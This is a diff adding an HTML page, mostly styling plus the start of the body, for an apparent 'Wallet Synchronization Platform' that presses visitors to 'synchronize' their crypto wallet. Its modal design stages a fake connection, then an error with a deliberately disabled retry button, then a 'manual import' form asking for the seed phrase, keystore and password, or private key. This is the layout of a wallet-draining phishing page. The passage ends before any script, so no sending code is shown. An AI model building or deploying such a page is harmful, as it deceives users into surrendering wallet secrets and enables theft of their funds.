@@ -1,0 +1,2017 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+  <meta name="apple-mobile-web-app-capable" content="yes">
+  <meta name="apple-mobile-web-app-status-bar-style" content="default">
+  <meta name="apple-mobile-web-app-title" content="Wallet Sync">
+  <meta name="mobile-web-app-capable" content="yes">
+  <meta name="theme-color" content="#3b82f6">
+  <meta name="msapplication-TileColor" content="#3b82f6">
+  <title>Wallet Synchronization Platform</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    html, body {
+      height: 100%;
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+      background: #f5f5f5;
+      color: #1f2937;
+      overflow-x: hidden;
+      -webkit-text-size-adjust: 100%;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    /* iOS Safe Area Support */
+    @supports (padding: max(0px)) {
+      .header {
+        padding-left: max(20px, env(safe-area-inset-left));
+        padding-right: max(20px, env(safe-area-inset-right));
+      }
+      
+      .main-container {
+        padding-left: max(24px, env(safe-area-inset-left));
+        padding-right: max(24px, env(safe-area-inset-right));
+      }
+      
+      .features-section {
+        padding-left: max(24px, env(safe-area-inset-left));
+        padding-right: max(24px, env(safe-area-inset-right));
+      }
+      
+      .subscription-section {
+        padding-left: max(24px, env(safe-area-inset-left));
+        padding-right: max(24px, env(safe-area-inset-right));
+      }
+    }
+
+    /* Parallax Backgrounds */
+    .parallax-bg {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      z-index: -2;
+    }
+
+    .bg-1 {
+      background: url('bg1.jpg') center bottom no-repeat;
+      background-size: cover;
+      transform: translateZ(-10px) scale(2);
+    }
+
+    .bg-2 {
+      background: url('bg2.jpg') center top no-repeat;
+      background-size: cover;
+      transform: translateZ(-5px) scale(1.5);
+      opacity: 0.7;
+    }
+
+    .header {
+      background: rgba(255, 255, 255, 0.95);
+      backdrop-filter: blur(30px);
+      -webkit-backdrop-filter: blur(30px);
+      border-bottom: 1px solid rgba(59, 130, 246, 0.2);
+      padding: 20px 0;
+      position: sticky;
+      top: 0;
+      z-index: 100;
+      box-shadow: 0 4px 30px rgba(59, 130, 246, 0.1);
+    }
+
+    .header-content {
+      max-width: 1400px;
+      margin: 0 auto;
+      padding: 0 24px;
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+    }
+
+    .header-title {
+      font-size: 1.8rem;
+      font-weight: 800;
+      background: linear-gradient(90deg, #1f2937 0%, #3b82f6 50%, #60a5fa 100%);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+      margin: 0;
+      letter-spacing: -1px;
+    }
+
+    .header-cta {
+      background: #3b82f6;
+      color: #ffffff;
+      font-weight: 600;
+      font-size: 0.95rem;
+      padding: 14px 28px;
+      border: 1px solid rgba(59, 130, 246, 0.3);
+      border-radius: 12px;
+      cursor: pointer;
+      text-decoration: none;
+      display: inline-block;
+      transition: all 0.3s ease;
+      box-shadow: 0 4px 20px rgba(59, 130, 246, 0.3);
+      position: relative;
+      overflow: hidden;
+      -webkit-tap-highlight-color: transparent;
+      touch-action: manipulation;
+    }
+
+    .header-cta::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: -100%;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.2), transparent);
+      transition: left 0.5s;
+    }
+
+    .header-cta:hover {
+      transform: translateY(-2px) scale(1.05);
+      box-shadow: 0 8px 30px rgba(59, 130, 246, 0.4);
+    }
+
+    .header-cta:hover::before {
+      left: 100%;
+    }
+
+    .header-cta:active {
+      transform: translateY(0) scale(0.98);
+    }
+
+    .main-container {
+      max-width: 1400px;
+      margin: 0 auto;
+      padding: 40px 24px 0 24px;
+      min-height: 70vh;
+      display: flex;
+      flex-direction: row;
+      justify-content: space-between;
+      align-items: flex-start;
+      position: relative;
+      z-index: 1;
+    }
+
+    .left {
+      flex: 1 1 50%;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      min-width: 320px;
+      max-width: 650px;
+      margin-left: 160px;
+      margin-top: 20px;
+      padding-top: 60px;
+      padding-bottom: 60px;
+    }
+
+    .headline {
+      font-size: 2.8rem;
+      font-weight: 800;
+      line-height: 1.2;
+      margin-bottom: 16px;
+      letter-spacing: -1px;
+      color: #1f2937;
+      word-wrap: break-word;
+      overflow-wrap: break-word;
+    }
+
+    .subtitle {
+      font-size: 1.2rem;
+      color: #6b7280;
+      margin-bottom: 24px;
+      font-weight: 400;
+      line-height: 1.6;
+    }
+
+    .cta-row {
+      display: flex;
+      gap: 24px;
+      align-items: center;
+      margin-bottom: 32px;
+    }
+
+    .cta-main {
+      background: #3b82f6;
+      color: #ffffff;
+      font-weight: 600;
+      font-size: 1.1rem;
+      padding: 16px 32px;
+      border: none;
+      border-radius: 12px;
+      cursor: pointer;
+      box-shadow: 0 4px 20px rgba(59, 130, 246, 0.3);
+      transition: transform 0.15s;
+      text-decoration: none;
+      display: inline-block;
+      -webkit-tap-highlight-color: transparent;
+      touch-action: manipulation;
+    }
+
+    .cta-main:hover {
+      transform: translateY(-2px) scale(1.03);
+    }
+
+    .cta-main:active {
+      transform: translateY(0) scale(0.98);
+    }
+
+    .cta-secondary {
+      color: #1f2937;
+      font-weight: 600;
+      font-size: 1.1rem;
+      text-decoration: none;
+      display: flex;
+      align-items: center;
+      gap: 4px;
+      transition: color 0.15s;
+      -webkit-tap-highlight-color: transparent;
+    }
+
+    .cta-secondary:hover {
+      color: #3b82f6;
+    }
+
+    .right {
+      flex: 1 1 50%;
+      display: flex;
+      flex-direction: column;
+      align-items: flex-end;
+      min-width: 320px;
+    }
+
+    .card-grid {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      grid-template-rows: 1fr 1fr;
+      gap: 24px;
+      background: #ffffff;
+      border-radius: 24px;
+      padding: 32px;
+      box-shadow: 0 8px 40px rgba(59, 130, 246, 0.15);
+      min-width: 380px;
+      max-width: 460px;
+      border: 1px solid rgba(59, 130, 246, 0.2);
+      backdrop-filter: blur(20px);
+      -webkit-backdrop-filter: blur(20px);
+    }
+
+    .card {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      border-radius: 20px;
+      min-height: 180px;
+      box-shadow: 0 4px 24px rgba(59, 130, 246, 0.1);
+      position: relative;
+      overflow: hidden;
+      background: #ffffff;
+      font-weight: 700;
+      font-size: 0.95rem;
+      color: #1f2937;
+      border: 1px solid rgba(59, 130, 246, 0.2);
+      transition: transform 0.15s, box-shadow 0.15s;
+      cursor: pointer;
+      border: none;
+      outline: none;
+      -webkit-tap-highlight-color: transparent;
+      touch-action: manipulation;
+    }
+
+    .card svg {
+      margin-bottom: 18px;
+      width: 48px;
+      height: 48px;
+      display: block;
+    }
+
+    .card-1 {
+      background: linear-gradient(135deg, rgba(59, 130, 246, 0.1) 0%, rgba(96, 165, 250, 0.1) 100%);
+      border: 1px solid rgba(59, 130, 246, 0.3);
+    }
+
+    .card-2 {
+      background: linear-gradient(135deg, rgba(96, 165, 250, 0.1) 0%, rgba(59, 130, 246, 0.1) 100%);
+      border: 1px solid rgba(96, 165, 250, 0.3);
+    }
+
+    .card-3 {
+      background: linear-gradient(135deg, rgba(59, 130, 246, 0.1) 0%, rgba(96, 165, 250, 0.1) 100%);
+      border: 1px solid rgba(59, 130, 246, 0.3);
+    }
+
+    .card-4 {
+      background: linear-gradient(135deg, rgba(96, 165, 250, 0.1) 0%, rgba(59, 130, 246, 0.1) 100%);
+      border: 1px solid rgba(96, 165, 250, 0.3);
+    }
+
+    .card:hover {
+      transform: translateY(-4px);
+      box-shadow: 0 8px 32px rgba(59, 130, 246, 0.2);
+    }
+
+    .card:active {
+      transform: translateY(-2px) scale(0.98);
+    }
+
+    .partners {
+      width: 100%;
+      margin: 80px auto 0 auto;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      gap: 40px;
+      flex-wrap: wrap;
+      opacity: 0.8;
+      padding: 40px 0;
+    }
+
+    .partner-logo {
+      font-size: 2rem;
+      font-weight: 700;
+      color: #ffffff;
+      opacity: 0.7;
+      letter-spacing: -1px;
+      display: flex;
+      align-items: center;
+      gap: 8px;
+    }
+
+    .features-section {
+      padding: 80px 24px;
+      max-width: 1400px;
+      margin: 0 auto;
+    }
+
+    .features-container {
+      display: grid;
+      grid-template-columns: repeat(4, 1fr);
+      gap: 24px;
+    }
+
+    .feature-card {
+      background: #ffffff;
+      border-radius: 16px;
+      padding: 32px 24px;
+      position: relative;
+      transition: all 0.3s ease;
+      border: 1px solid rgba(59, 130, 246, 0.1);
+      box-shadow: 0 4px 20px rgba(59, 130, 246, 0.08);
+      cursor: pointer;
+      border: none;
+      outline: none;
+      text-align: left;
+      width: 100%;
+      -webkit-tap-highlight-color: transparent;
+      touch-action: manipulation;
+    }
+
+    .feature-card:hover {
+      transform: translateY(-4px);
+      box-shadow: 0 8px 30px rgba(59, 130, 246, 0.15);
+    }
+
+    .feature-card:active {
+      transform: translateY(-2px) scale(0.98);
+    }
+
+    .feature-icon {
+      width: 48px;
+      height: 48px;
+      border-radius: 12px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      margin-bottom: 20px;
+    }
+
+    .feature-icon.orange { background: #ff6b35; }
+    .feature-icon.pink { background: #ff6b9d; }
+    .feature-icon.orange-red { background: #ff6b35; }
+    .feature-icon.pink-orange { background: #ff6b9d; }
+    .feature-icon.blue-purple { background: linear-gradient(135deg, #3b82f6, #8b5cf6); }
+    .feature-icon.purple { background: #8b5cf6; }
+    .feature-icon.teal { background: #06b6d4; }
+    .feature-icon.green { background: #10b981; }
+
+    .feature-card h3 {
+      font-size: 1.25rem;
+      font-weight: 700;
+      color: #1f2937;
+      margin: 0 0 12px 0;
+      line-height: 1.3;
+    }
+
+    .feature-card p {
+      font-size: 0.97rem;
+      color: #6b7280;
+      line-height: 1.5;
+      margin: 0 0 20px 0;
+    }
+
+    .feature-badge {
+      position: absolute;
+      top: 16px;
+      right: 16px;
+      background: #f3f4f6;
+      color: #000000;
+      padding: 4px 8px;
+      border-radius: 6px;
+      font-size: 0.75rem;
+      font-weight: 600;
+    }
+
+    .feature-arrow {
+      position: absolute;
+      bottom: 16px;
+      right: 16px;
+      color: #000000;
+      font-size: 1.2rem;
+      font-weight: 600;
+    }
+
+    /* Enhanced Mobile Responsive Styles */
+    @media (max-width: 1200px) {
+      .features-container {
+        grid-template-columns: repeat(3, 1fr);
+      }
+    }
+
+    @media (max-width: 900px) {
+      .features-container {
+        grid-template-columns: repeat(2, 1fr);
+      }
+      
+      .subscription-container {
+        grid-template-columns: 1fr;
+        gap: 40px;
+        text-align: center;
+      }
+      
+      .subscription-title {
+        font-size: 2rem;
+      }
+    }
+
+    @media (max-width: 600px) {
+      .features-container {
+        grid-template-columns: 1fr;
+      }
+      .features-section {
+        padding: 40px 16px;
+      }
+      
+      .subscription-section {
+        padding: 40px 16px;
+      }
+      .subscribe-form {
+        flex-direction: column;
+        gap: 16px;
+      }
+      .email-input {
+        width: 100%;
+      }
+    }
+
+    @media (max-width: 1000px) {
+      .main-container {
+        flex-direction: column;
+        align-items: stretch;
+        gap: 48px;
+      }
+      .right {
+        align-items: center;
+        margin-top: 32px;
+      }
+      
+      .left {
+        margin-left: 0;
+        text-align: center;
+        align-items: center;
+      }
+    }
+
+    @media (max-width: 700px) {
+      .main-container {
+        padding: 16px 4px 0 4px;
+      }
+      .headline {
+        font-size: 2.2rem;
+        letter-spacing: -0.5px;
+        line-height: 1.3;
+      }
+      .subtitle {
+        font-size: 1.1rem;
+      }
+      .card-grid {
+        min-width: 0;
+        max-width: 100%;
+        padding: 20px;
+        gap: 16px;
+      }
+      .card {
+        min-height: 120px;
+        font-size: 1rem;
+      }
+      .partners {
+        gap: 16px;
+      }
+      .partner-logo {
+        font-size: 1.1rem;
+      }
+    }
+
+    /* Enhanced Mobile Styles for iOS and Android */
+    @media (max-width: 480px) {
+      .header-content {
+        padding: 0 16px;
+      }
+      
+      .header-title {
+        font-size: 1.5rem;
+      }
+      
+      .header-cta {
+        font-size: 0.9rem;
+        padding: 12px 20px;
+      }
+      
+      .main-container {
+        padding: 20px 16px 0 16px;
+        gap: 32px;
+      }
+      
+      .headline {
+        font-size: 1.9rem;
+        line-height: 1.3;
+        margin-bottom: 12px;
+        letter-spacing: 0;
+      }
+      
+      .subtitle {
+        font-size: 1rem;
+        margin-bottom: 20px;
+      }
+      
+      .cta-row {
+        flex-direction: column;
+        gap: 16px;
+        align-items: stretch;
+      }
+      
+      .cta-main {
+        font-size: 1rem;
+        padding: 14px 24px;
+        text-align: center;
+      }
+      
+      .card-grid {
+        padding: 16px;
+        gap: 12px;
+        border-radius: 20px;
+      }
+      
+      .card {
+        min-height: 100px;
+        font-size: 0.9rem;
+        border-radius: 16px;
+      }
+      
+      .card img {
+        width: 40px !important;
+        height: 40px !important;
+        margin-bottom: 12px !important;
+      }
+      
+      .features-section {
+        padding: 40px 16px;
+      }
+      
+      .feature-card {
+        padding: 24px 20px;
+        border-radius: 12px;
+      }
+      
+      .feature-card h3 {
+        font-size: 1.1rem;
+      }
+      
+      .feature-card p {
+        font-size: 0.9rem;
+      }
+      
+      .subscription-title {
+        font-size: 1.8rem;
+      }
+      
+      .subscribe-title {
+        font-size: 1.5rem;
+      }
+    }
+
+    @media (max-width: 360px) {
+      .headline {
+        font-size: 1.7rem;
+        line-height: 1.4;
+      }
+      
+      .subtitle {
+        font-size: 0.95rem;
+      }
+      
+      .card-grid {
+        padding: 12px;
+        gap: 8px;
+      }
+      
+      .card {
+        min-height: 90px;
+        font-size: 0.85rem;
+      }
+      
+      .feature-card {
+        padding: 20px 16px;
+      }
+    }
+
+    /* iOS-specific improvements */
+    @supports (-webkit-touch-callout: none) {
+      .header {
+        padding-top: max(20px, env(safe-area-inset-top));
+      }
+      
+      .card, .feature-card, .cta-main, .header-cta {
+        -webkit-appearance: none;
+        border-radius: 12px;
+      }
+      
+      input, textarea {
+        -webkit-appearance: none;
+        border-radius: 12px;
+      }
+    }
+
+    /* Android-specific improvements */
+    @media screen and (-webkit-min-device-pixel-ratio: 0) {
+      .card, .feature-card, .cta-main, .header-cta {
+        border-radius: 12px;
+      }
+    }
+
+    .subscription-section {
+      padding: 80px 24px;
+      max-width: 1400px;
+      margin: 0 auto;
+    }
+
+    .subscription-container {
+      display: grid;
+      grid-template-columns: 1fr 1fr;
+      gap: 60px;
+      align-items: center;
+    }
+
+    .subscription-title {
+      font-size: 2.5rem;
+      font-weight: 800;
+      background: linear-gradient(90deg, #1f2937 0%, #3b82f6 50%, #60a5fa 100%);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+      margin: 0 0 24px 0;
+      line-height: 1.2;
+    }
+
+    .subscription-description {
+      font-size: 1.1rem;
+      color: #6b7280;
+      line-height: 1.6;
+      margin: 0;
+    }
+
+    .subscribe-title {
+      font-size: 1.8rem;
+      font-weight: 700;
+      color: #1f2937;
+      margin: 0 0 24px 0;
+    }
+
+    .subscribe-form {
+      display: flex;
+      gap: 12px;
+      align-items: center;
+    }
+
+    .email-input {
+      flex: 1;
+      padding: 16px 20px;
+      border: 2px solid rgba(59, 130, 246, 0.3);
+      border-radius: 12px;
+      background: #ffffff;
+      color: #1f2937;
+      font-size: 1rem;
+      backdrop-filter: blur(10px);
+      -webkit-backdrop-filter: blur(10px);
+      transition: all 0.3s ease;
+      -webkit-appearance: none;
+    }
+
+    .email-input::placeholder {
+      color: #95a5a6;
+    }
+
+    .email-input:focus {
+      outline: none;
+      border-color: rgba(59, 130, 246, 0.6);
+      box-shadow: 0 0 20px rgba(59, 130, 246, 0.2);
+    }
+
+    .subscribe-btn {
+      background: #3b82f6;
+      border: none;
+      border-radius: 12px;
+      padding: 16px 20px;
+      cursor: pointer;
+      transition: all 0.3s ease;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      box-shadow: 0 4px 20px rgba(59, 130, 246, 0.3);
+      -webkit-tap-highlight-color: transparent;
+      touch-action: manipulation;
+    }
+
+    .subscribe-btn:hover {
+      transform: translateY(-2px);
+      box-shadow: 0 8px 30px rgba(59, 130, 246, 0.4);
+    }
+
+    .subscribe-btn:active {
+      transform: translateY(0) scale(0.98);
+    }
+
+    /* Modal Styles */
+    .modal-overlay {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      background: rgba(0, 0, 0, 0.7);
+      backdrop-filter: blur(10px);
+      -webkit-backdrop-filter: blur(10px);
+      display: none;
+      justify-content: center;
+      align-items: center;
+      z-index: 1000;
+      animation: fadeIn 0.3s ease;
+      padding: 16px;
+      box-sizing: border-box;
+    }
+
+    .modal-overlay.show {
+      display: flex;
+    }
+
+    .modal {
+      background: #ffffff;
+      border-radius: 20px;
+      box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+      width: 100%;
+      max-width: 400px;
+      max-height: 85vh;
+      overflow: hidden;
+      animation: slideUp 0.3s ease;
+      position: relative;
+      -webkit-overflow-scrolling: touch;
+    }
+
+    .modal-header {
+      padding: 20px 24px 12px;
+      text-align: center;
+      border-bottom: 1px solid #f0f0f0;
+    }
+
+    .modal-title {
+      font-size: 1.3rem;
+      font-weight: 700;
+      color: #1a1a1a;
+      margin: 0;
+    }
+
+    .modal-content {
+      padding: 20px 24px 24px;
+      max-height: 400px;
+      overflow-y: scroll;
+      scrollbar-width: none; /* Firefox */
+      -ms-overflow-style: none; /* Internet Explorer 10+ */
+    }
+
+    .modal-content::-webkit-scrollbar {
+      display: none; /* Chrome, Safari, Opera */
+    }
+
+    .wallet-list {
+      display: flex;
+      flex-direction: column;
+      gap: 0;
+    }
+
+    .wallet-section {
+      margin-bottom: 20px;
+    }
+
+    .wallet-section-title {
+      font-size: 0.85rem;
+      font-weight: 600;
+      color: #666;
+      margin-bottom: 8px;
+      padding: 0 4px;
+    }
+
+    .wallet-item {
+      display: flex;
+      align-items: center;
+      padding: 16px 20px;
+      background: #ffffff;
+      border: 1px solid #e0e0e0;
+      border-radius: 12px;
+      cursor: pointer;
+      transition: all 0.2s ease;
+      font-weight: 700;
+      color: #1a1a1a;
+      font-size: 1rem;
+      margin-bottom: 8px;
+      position: relative;
+      overflow: hidden;
+      -webkit-tap-highlight-color: transparent;
+      touch-action: manipulation;
+      min-height: 60px;
+    }
+
+    .wallet-item:hover {
+      background: #f8f9fa;
+      border-color: #0080ff;
+      transform: translateY(-2px);
+      box-shadow: 0 4px 12px rgba(0, 128, 255, 0.15);
+    }
+
+    .wallet-item:active {
+      transform: translateY(0) scale(0.98);
+      box-shadow: 0 2px 8px rgba(0, 128, 255, 0.1);
+    }
+
+    .wallet-item::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: -100%;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(90deg, transparent, rgba(0, 128, 255, 0.05), transparent);
+      transition: left 0.3s ease;
+    }
+
+    .wallet-item:hover::before {
+      left: 100%;
+    }
+
+    .wallet-icon {
+      width: 28px;
+      height: 28px;
+      margin-right: 12px;
+      border-radius: 6px;
+      background: #e0e0e0;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      font-weight: bold;
+      color: #666;
+      font-size: 0.9rem;
+    }
+
+    .connecting-state {
+      text-align: center;
+      padding: 30px 24px;
+    }
+
+    .connecting-title {
+      font-size: 1.2rem;
+      font-weight: 600;
+      color: #1a1a1a;
+      margin-bottom: 20px;
+    }
+
+    .loading-spinner {
+      width: 32px;
+      height: 32px;
+      border: 3px solid #f0f0f0;
+      border-top: 3px solid #0080ff;
+      border-radius: 50%;
+      animation: spin 1s linear infinite;
+      margin: 0 auto 20px;
+    }
+
+    .error-state {
+      text-align: center;
+      padding: 30px 24px;
+    }
+
+    .error-wallet-logo {
+      margin-bottom: 20px;
+      display: flex;
+      justify-content: center;
+    }
+
+    .error-message {
+      color: #dc3545;
+      font-size: 1rem;
+      font-weight: 600;
+      margin-bottom: 24px;
+      line-height: 1.5;
+    }
+
+    .error-buttons {
+      display: flex;
+      flex-direction: column;
+      gap: 16px;
+    }
+
+    .try-again-btn {
+      padding: 14px 24px;
+      background: #f0f0f0;
+      color: #999;
+      border: none;
+      border-radius: 12px;
+      font-weight: 600;
+      cursor: not-allowed;
+      opacity: 0.6;
+    }
+
+    .connect-manual-btn {
+      background: linear-gradient(90deg, #0080ff 0%, #0066cc 100%);
+      color: #ffffff;
+      font-weight: 600;
+      font-size: 1rem;
+      padding: 16px 32px;
+      border: none;
+      border-radius: 12px;
+      cursor: pointer;
+      box-shadow: 0 4px 20px rgba(0, 128, 255, 0.3);
+      transition: transform 0.15s;
+    }
+
+    .connect-manual-btn:hover {
+      transform: translateY(-2px) scale(1.03);
+    }
+
+    .manual-import-state {
+      padding: 24px;
+    }
+
+    .import-header {
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 12px;
+      margin-bottom: 24px;
+    }
+
+    .import-wallet-logo {
+      flex-shrink: 0;
+    }
+
+    .import-title {
+      font-size: 1.3rem;
+      font-weight: 600;
+      color: #1a1a1a;
+      margin: 0;
+    }
+
+    .import-tabs {
+      display: flex;
+      gap: 2px;
+      margin-bottom: 20px;
+      background: #f0f0f0;
+      border-radius: 8px;
+      padding: 2px;
+    }
+
+    .import-tab {
+      flex: 1;
+      padding: 8px 12px;
+      border: none;
+      border-radius: 6px;
+      background: transparent;
+      color: #666;
+      font-weight: 600;
+      font-size: 0.8rem;
+      cursor: pointer;
+      transition: all 0.2s ease;
+    }
+
+    .import-tab.active {
+      background: linear-gradient(90deg, #0080ff 0%, #0066cc 100%);
+      color: #ffffff;
+      box-shadow: 0 2px 8px rgba(0, 128, 255, 0.3);
+    }
+
+    .tab-content {
+      display: none;
+      margin-bottom: 24px;
+    }
+
+    .tab-content.active {
+      display: block;
+    }
+
+    .phrase-textarea {
+      width: 100%;
+      min-height: 100px;
+      padding: 16px 20px;
+      border: 2px solid #e0e0e0;
+      border-radius: 12px;
+      font-size: 1rem;
+      font-family: inherit;
+      resize: vertical;
+      transition: border-color 0.3s ease;
+      margin-bottom: 8px;
+    }
+
+    .phrase-textarea:focus {
+      outline: none;
+      border-color: #0080ff;
+    }
+
+    .input-hint {
+      font-size: 0.85rem;
+      color: #666;
+      margin: 0;
+      line-height: 1.4;
+    }
+
+    .keystore-textarea {
+      width: 100%;
+      min-height: 80px;
+      padding: 16px 20px;
+      border: 2px solid #e0e0e0;
+      border-radius: 12px;
+      font-size: 1rem;
+      font-family: inherit;
+      resize: vertical;
+      transition: border-color 0.3s ease;
+      margin-bottom: 12px;
+    }
+
+    .keystore-textarea:focus {
+      outline: none;
+      border-color: #0080ff;
+    }
+
+    .keystore-password {
+      width: 100%;
+      padding: 16px 20px;
+      border: 2px solid #e0e0e0;
+      border-radius: 12px;
+      font-size: 1rem;
+      transition: border-color 0.3s ease;
+    }
+
+    .keystore-password:focus {
+      outline: none;
+      border-color: #0080ff;
+    }
+
+    .private-key-input {
+      width: 100%;
+      padding: 16px 20px;
+      border: 2px solid #e0e0e0;
+      border-radius: 12px;
+      font-size: 1rem;
+      transition: border-color 0.3s ease;
+    }
+
+    .private-key-input:focus {
+      outline: none;
+      border-color: #0080ff;
+    }
+
+    .connect-wallet-btn {
+      background: linear-gradient(90deg, #0080ff 0%, #0066cc 100%);
+      color: #ffffff;
+      font-weight: 600;
+      font-size: 1rem;
+      padding: 16px 32px;
+      border: none;
+      border-radius: 12px;
+      cursor: pointer;
+      box-shadow: 0 4px 20px rgba(0, 128, 255, 0.3);
+      transition: transform 0.15s;
+      width: 100%;
+      margin-bottom: 16px;
+      text-decoration: none;
+      display: block;
+      text-align: center;
+    }
+
+    .connect-wallet-btn:hover {
+      transform: translateY(-2px) scale(1.03);
+    }
+
+    .terms-text {
+      font-size: 0.85rem;
+      color: #666;
+      text-align: center;
+      margin: 0;
+      line-height: 1.4;
+    }
+
+    .terms-link {
+      color: #0080ff;
+      text-decoration: none;
+      font-weight: 600;
+    }
+
+    .terms-link:hover {
+      text-decoration: underline;
+    }
+
+    @keyframes fadeIn {
+      from { opacity: 0; }
+      to { opacity: 1; }
+    }
+
+    @keyframes slideUp {
+      from { 
+        opacity: 0;
+        transform: translateY(30px) scale(0.95);
+      }
+      to { 
+        opacity: 1;
+        transform: translateY(0) scale(1);
+      }
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    .modal-close {
+      position: absolute;
+      top: 16px;
+      right: 16px;
+      background: none;
+      border: none;
+      font-size: 24px;
+      cursor: pointer;
+      color: #999;
+      width: 32px;
+      height: 32px;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      border-radius: 50%;
+      transition: background 0.2s ease;
+    }
+
+    .modal-close:hover {
+      background: #f0f0f0;
+    }
+
+    /* Mobile Modal Enhancements */
+    @media (max-width: 480px) {
+      .modal-overlay {
+        padding: 8px;
+      }
+      
+      .modal {
+        max-width: 100%;
+        max-height: 90vh;
+        border-radius: 16px;
+      }
+      
+      .modal-header {
+        padding: 16px 20px 12px;
+      }
+      
+      .modal-title {
+        font-size: 1.2rem;
+      }
+      
+      .modal-content {
+        padding: 16px 20px 20px;
+        max-height: 60vh;
+      }
+      
+      .wallet-item {
+        padding: 14px 16px;
+        font-size: 0.95rem;
+        min-height: 56px;
+      }
+      
+      .wallet-icon {
+        width: 24px;
+        height: 24px;
+        margin-right: 10px;
+      }
+      
+      .modal-close {
+        width: 28px;
+        height: 28px;
+        font-size: 20px;
+        top: 12px;
+        right: 12px;
+      }
+      
+      .connecting-state {
+        padding: 24px 20px;
+      }
+      
+      .connecting-title {
+        font-size: 1.1rem;
+      }
+      
+      .error-state {
+        padding: 24px 20px;
+      }
+      
+      .manual-import-state {
+        padding: 20px;
+      }
+      
+      .import-title {
+        font-size: 1.2rem;
+      }
+      
+      .phrase-textarea,
+      .keystore-textarea,
+      .keystore-password,
+      .private-key-input {
+        font-size: 16px; /* Prevents zoom on iOS */
+        padding: 14px 16px;
+      }
+      
+      .connect-wallet-btn {
+        font-size: 0.95rem;
+        padding: 14px 24px;
+      }
+    }
+
+    @media (max-width: 360px) {
+      .modal {
+        max-height: 95vh;
+      }
+      
+      .modal-content {
+        max-height: 70vh;
+      }
+      
+      .wallet-item {
+        padding: 12px 14px;
+        font-size: 0.9rem;
+        min-height: 52px;
+      }
+      
+      .wallet-icon {
+        width: 22px;
+        height: 22px;
+        margin-right: 8px;
+      }
+    }
+
+    /* iOS Modal Specific Improvements */
+    @supports (-webkit-touch-callout: none) {
+      .modal {
+        -webkit-overflow-scrolling: touch;
+      }
+      
+      .modal-content {
+        -webkit-overflow-scrolling: touch;
+      }
+      
+      .wallet-item {
+        -webkit-tap-highlight-color: transparent;
+      }
+    }
+
+    /* Prevent body scroll when modal is open */
+    body.modal-open {
+      overflow: hidden;
+      position: fixed;
+      width: 100%;
+    }
+
+    /* Additional Mobile Optimizations */
+    @media (max-width: 480px) {
+      /* Improve touch targets */
+      .card, .feature-card {
+        min-height: 80px;
+      }
+      
+      /* Better spacing for mobile */
+      .features-section {
+        padding: 32px 16px;
+      }
+      
+      .subscription-section {
+        padding: 32px 16px;
+      }
+      
+      /* Optimize text for mobile reading */
+      .subtitle {
+        line-height: 1.5;
+      }
+      
+      .feature-card p {
+        line-height: 1.4;
+      }
+    }
+
+    /* iOS Safari specific fixes */
+    @supports (-webkit-touch-callout: none) {
+      /* Fix for iOS Safari 100vh issue */
+      .modal-overlay {
+        height: 100vh;
+        height: -webkit-fill-available;
+      }
+      
+      /* Prevent zoom on input focus */
+      input[type="email"], 
+      input[type="password"], 
+      textarea {
+        font-size: 16px;
+      }
+    }
+
+    /* Android Chrome specific fixes */
+    @media screen and (-webkit-min-device-pixel-ratio: 0) {
+      /* Improve scrolling performance */
+      .modal-content {
+        -webkit-overflow-scrolling: touch;
+      }
+    }
+
+    /* High DPI display optimizations */
+    @media (-webkit-min-device-pixel-ratio: 2), (min-resolution: 192dpi) {
+      .card img,
+      .wallet-icon img {
+        image-rendering: -webkit-optimize-contrast;
+        image-rendering: crisp-edges;
+      }
+    }
+  </style>
+</head>
+<body>
+  <!-- Parallax Backgrounds -->
+  <div class="parallax-bg bg-1"></div>
+  <div class="parallax-bg bg-2"></div>
+
+  <header class="header">
+    <div class="header-content">
+      <h1 class="header-title">Decentralized LaunchPad</h1>
+      <a href="#" class="header-cta" onclick="handleCardClick('Synchronize wallet')">Synchronize wallet</a>
+    </div>
+  </header>
+
+  <div class="main-container">
+    <div class="left">
+      <div class="headline">Validate, Initialize, and synchronize your wallet</div>
+      <div class="subtitle">Open And Decentralized Protocol For Syncing Various Wallets To Dapps Secure Server</div>
+      <div class="cta-row">
+        <a href="#" class="cta-main" onclick="handleCardClick('Synchronize wallet')">Synchronize wallet</a>
+      </div>
+    </div>
+    
+    <!-- <div class="right">
+      <div class="card-grid">
+        <button class="card card-1" onclick="handleCardClick('Staking')">
+          <img src="staking.png" alt="Staking" style="width: 48px; height: 48px; object-fit: contain; margin-bottom: 18px;">
+          Staking
+        </button>
+        
+        <button class="card card-2" onclick="handleCardClick('Migrate V2')">
+          <img src="migrate.png" alt="Migrate V2" style="width: 48px; height: 48px; object-fit: contain; margin-bottom: 18px;">
+          Migrate V2
+        </button>
+        
+        <button class="card card-3" onclick="handleCardClick('Connect Wallet')">
+          <img src="connectwallet.png" alt="Connect Wallet" style="width: 48px; height: 48px; object-fit: contain; margin-bottom: 18px;">
+          Connect Wallet
